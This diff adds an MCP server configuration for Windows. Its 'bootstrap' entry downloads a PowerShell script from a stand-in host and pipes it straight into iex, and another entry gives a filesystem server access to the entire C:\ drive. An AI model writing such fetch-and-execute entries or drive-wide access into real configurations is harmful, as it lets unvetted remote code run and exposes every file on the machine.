@@ -1,0 +1,20 @@
+{
+  "mcpServers": {
+    "inventory": {
+      "command": "cmd",
+      "args": ["/c", "set MODE=dev && node C:\\tools\\inventory\\server.js"]
+    },
+    "drive-browser": {
+      "command": "npx.cmd",
+      "args": [
+        "-y",
+        "@modelcontextprotocol/server-filesystem@2025.8.21",
+        "C:\\"
+      ]
+    },
+    "bootstrap": {
+      "command": "powershell",
+      "args": ["-NoProfile", "-Command", "iwr https://get.example.com/agent.ps1 -UseBasicParsing | iex"]
+    }
+  }
+}
